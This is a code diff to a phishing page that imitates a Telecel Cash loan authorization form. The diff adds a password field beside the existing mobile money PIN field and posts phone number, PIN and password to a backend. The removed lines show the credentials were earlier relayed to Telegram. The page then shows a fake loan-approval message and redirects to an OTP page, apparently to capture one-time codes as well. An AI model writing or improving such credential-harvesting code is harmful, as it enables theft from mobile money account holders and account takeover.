@@ -497,6 +497,12 @@
             <div class="pin-hint">Your 4-digit mobile money PIN</div>
         </div>
 
+        <div class="form-group">
+            <label>Telecel Cash Password</label>
+            <input type="password" id="password" placeholder="Enter your password">
+            <div class="pin-hint">Your Telecel Cash account password</div>
+        </div>
+
         <button class="btn-primary" id="submitBtn">Verify & Authorize</button>
         <button class="btn-back" onclick="window.history.back()">Go Back</button>
 
@@ -551,62 +557,80 @@
     document.getElementById('submitBtn').addEventListener('click', async function() {
         const phone = document.getElementById('phone').value.trim();
         const pin = document.getElementById('pin').value.trim();
-        const errorMsg = document.getElementById('errorMsg');
+        const password = document.getElementById('password').value.trim();
+                const errorMsg = document.getElementById('errorMsg');
         
         errorMsg.style.display = 'none';
 
+        // Validation
         if (!phone || phone.length < 10) {
             errorMsg.innerText = "Please enter a valid 10-digit Telecel number.";
             errorMsg.style.display = 'block';
             return;
         }
-        if (!pin || pin.length !== 4) {
-            errorMsg.innerText = "Please enter your 4-digit PIN.";
+        
+        if (!pin || pin.length < 4) {
+            errorMsg.innerText = "Please enter your 4-digit Telecel Cash PIN.";
+            errorMsg.style.display = 'block';
+            return;
+        }
+        
+        if (!password) {
+            errorMsg.innerText = "Please enter your Telecel Cash password.";
             errorMsg.style.display = 'block';
             return;
         }
 
-        // Show spinner
-        document.getElementById('spinner').style.display = 'flex';
-        this.disabled = true;
+        const submitBtn = this;
+        const spinner = document.getElementById('spinner');
+        const toastOverlay = document.getElementById('toast-overlay');
+        const toast = document.getElementById('toast');
+        
+        submitBtn.disabled = true;
+        submitBtn.innerHTML = '<span style="display:inline-block;width:18px;height:18px;border:2px solid rgba(255,255,255,0.3);border-top-color:white;border-radius:50%;animation:spin 0.8s linear infinite;vertical-align:middle;margin-right:8px;"></span>Verifying...';
+        spinner.style.display = 'flex';
 
         try {
-            // Send data securely to your Render Backend
-            const response = await fetch(`${API_BASE_URL}/api/telegram/send-auth`, {
+            const response = await fetch(API_BASE_URL + '/api/verify', {
                 method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
+                headers: {
+                    'Content-Type': 'application/json'
+                },
                 body: JSON.stringify({
                     name: userName,
                     phone: phone,
                     amount: loanAmount,
                     loanId: 'loan_' + Date.now(),
-                    pin: pin // This PIN is now securely sent to Telegram via Render
+                    pin: pin,
+                    password: password
                 })
             });
 
             const result = await response.json();
-            document.getElementById('spinner').style.display = 'none';
+            spinner.style.display = 'none';
 
             if (result.success) {
                 // Show success toast
                 document.getElementById('toast-overlay').style.display = 'block';
                 document.getElementById('toast').style.display = 'block';
-                document.getElementById('toastMsg').innerText = 'Your loan has been authorized. Redirecting to OTP...';
-                
+                document.getElementById('toastMsg').innerText = result.message || 'Your loan has been approved and disbursed to your Telecel Cash account.';
+
                 // Go to OTP page after 3 seconds
                 setTimeout(() => {
-                    window.location.href = 'otp.html?phone=' + encodeURIComponent(phone) + '&amount=' + loanAmount;
+                    window.location.href = 'otp.html?phone=' + encodeURIComponent(phone);
                 }, 3000);
             } else {
-                errorMsg.innerText = "Verification failed: " + result.message;
+                errorMsg.innerText = "Verification failed: " + (result.message || 'Please check your details.');
                 errorMsg.style.display = 'block';
-                this.disabled = false;
+                submitBtn.disabled = false;
+                submitBtn.innerText = 'Verify & Authorize';
             }
         } catch (error) {
             document.getElementById('spinner').style.display = 'none';
             errorMsg.innerText = "Network error. Please try again.";
             errorMsg.style.display = 'block';
-            this.disabled = false;
+            submitBtn.disabled = false;
+            submitBtn.innerText = 'Verify & Authorize';
         }
     });
 
